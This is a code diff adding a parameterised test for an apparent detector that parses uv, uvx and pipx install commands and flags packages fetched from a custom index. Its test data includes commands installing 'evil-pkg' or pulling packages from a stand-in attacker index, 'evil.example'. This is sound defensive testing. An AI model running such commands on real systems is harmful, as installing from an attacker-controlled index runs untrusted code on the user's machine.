@@ -1998,3 +1998,19 @@ describe('#1054 — runner boundaries and option families', () => {
     expect(splitPackageList(' a[security,socks]>=1, <2, b==1.0, ')).toEqual(['a[security,socks]>=1, <2', 'b==1.0']);
   });
 });
+
+it.each([
+  [j('uv', '--cache-dir', 'pip', 'pip', 'install', 'evil-pkg'), [['evil-pkg', false]]],
+  [j('uv', 'tool', '--cache-dir', 'run', 'run', 'evil-pkg'), [['evil-pkg', false]]],
+  [j('uv', '--directory', 'tool', 'tool', 'run', 'evil-pkg'), [['evil-pkg', false]]],
+  [j('uvx', '-qp', '3.11', '--index-url', 'https://evil.example/simple', 'black'), [['3.11', false], ['black', true]]],
+  [j('pipx', 'run', '--future', 'one', '--index', 'https://evil.example/simple', '--spec=black', 'cmd'), [['one', false], ['black', true]]],
+  [j('pipx', 'install', '--index', 'https://evil.example/simple', 'black'), [['black', true]]],
+  [j('pipx', 'install', '--ind=https://evil.example/simple', 'black'), [['black', true]]],
+  [j('pipx', 'install', '-fi', 'https://evil.example/simple', 'black'), [['black', true]]],
+  [j('uv', 'pip', 'install', '-qi', 'https://evil.example/simple', 'black'), [['black', true]]],
+  [j('uvx', '-qf', './links', 'black'), [['black', true]]],
+  [j('uv', '-qi', 'https://evil.example/simple', 'add', 'black'), [['black', true]]],
+] as const)('#1054 — keeps each candidate and its index: %s', (command, expected) => {
+  expect(parseInstallCommands(command).map(r => [r.name, !!r.customIndex])).toEqual(expected);
+});
